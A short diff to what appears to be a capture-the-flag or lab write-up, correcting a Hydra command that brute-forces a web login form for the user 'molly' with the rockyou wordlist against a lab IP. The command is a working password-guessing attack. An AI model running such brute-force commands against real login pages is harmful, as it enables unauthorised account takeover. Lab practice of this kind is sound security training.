@@ -14,7 +14,7 @@ hydra -l <username> -P <wordlist> 10.80.144.137 http-post-form "/:username=^USER
 ```
 
 ```bash
-hydra -l molly -P rockyou.txt 10.80.144.137 http-post-form "/:username=^USER^&password=^PASS^:F=Your username or password is incorrect." -V
+hydra -l molly -P rockyou.txt 10.80.144.137 http-post-form "/login:username=^USER^&password=^PASS^:F=Your username or password is incorrect." -V
 ```
 
 
